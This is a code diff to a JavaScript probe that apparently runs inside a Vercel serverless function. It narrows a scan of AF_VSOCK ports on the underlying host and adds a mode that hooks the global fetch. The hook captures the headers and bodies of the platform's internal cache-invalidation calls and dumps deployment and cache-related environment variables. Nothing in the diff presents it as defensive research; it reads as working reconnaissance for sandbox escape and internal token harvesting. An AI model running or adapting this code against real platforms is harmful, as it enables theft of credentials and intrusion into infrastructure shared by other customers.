@@ -677,14 +677,14 @@ else:
     try {
       const net = require('net');
       const vsockResults = [];
-      const vsockPorts = [2049, 1024, 1025, 1026, 2050, 3000, 8080, 9090, 50051, 6000, 6001];
+      const vsockPorts = [2049, 1024, 1025, 50051, 6000];
       for (const port of vsockPorts) {
         try {
           const pyR = execSync(`python3 -I -c "
 import socket,sys
 try:
     s=socket.socket(socket.AF_VSOCK,socket.SOCK_STREAM)
-    s.settimeout(2)
+    s.settimeout(1)
     s.connect((2,${port}))
     print('CONNECTED')
     try:
@@ -694,7 +694,7 @@ try:
     s.close()
 except Exception as e:
     print('FAIL='+str(e))
-" 2>&1`, { timeout: 4000 }).toString().trim();
+" 2>&1`, { timeout: 3000 }).toString().trim();
           vsockResults.push({ port, result: pyR });
         } catch(e) {
           vsockResults.push({ port, result: 'TIMEOUT' });
@@ -765,6 +765,39 @@ except Exception as e:
       .filter(([k]) => k.match(/^(VERCEL|AWS|INTERNAL|__NEXT|NODE|LAMBDA|RUNTIME)/))
       .map(([k, v]) => `${k}=${v.substring(0, 200)}`)
       .sort();
+  }
+
+  if (mode === 'cache-invalidate') {
+    results.cache = {};
+    const origFetch = globalThis.fetch;
+    const intercepted = [];
+    globalThis.fetch = async (url, opts) => {
+      const entry = {
+        url: typeof url === 'string' ? url : url.url,
+        method: opts?.method || 'GET',
+        headers: {},
+        body: opts?.body ? String(opts.body).substring(0, 500) : null
+      };
+      if (opts?.headers) {
+        const h = opts.headers instanceof Headers ? Object.fromEntries(opts.headers) :
+                  (typeof opts.headers === 'object' ? opts.headers : {});
+        for (const [k, v] of Object.entries(h)) {
+          entry.headers[k] = String(v).substring(0, 2000);
+        }
+      }
+      intercepted.push(entry);
+      return origFetch(url, opts);
+    };
+    try {
+      const { invalidateByTag } = await import('@vercel/functions');
+      const r = await invalidateByTag('cross-project-test');
+      results.cache.result = r;
+    } catch(e) { results.cache.err = e.message; }
+    globalThis.fetch = origFetch;
+    results.cache.intercepted = intercepted;
+    results.cache.env = Object.entries(process.env)
+      .filter(([k]) => /CACHE|INVALIDAT|REVALIDAT|CDN|PURGE|IPC|DEPLOY/i.test(k))
+      .map(([k, v]) => `${k}=${v.substring(0, 100)}`);
   }
 
   if (mode === 'kms') {
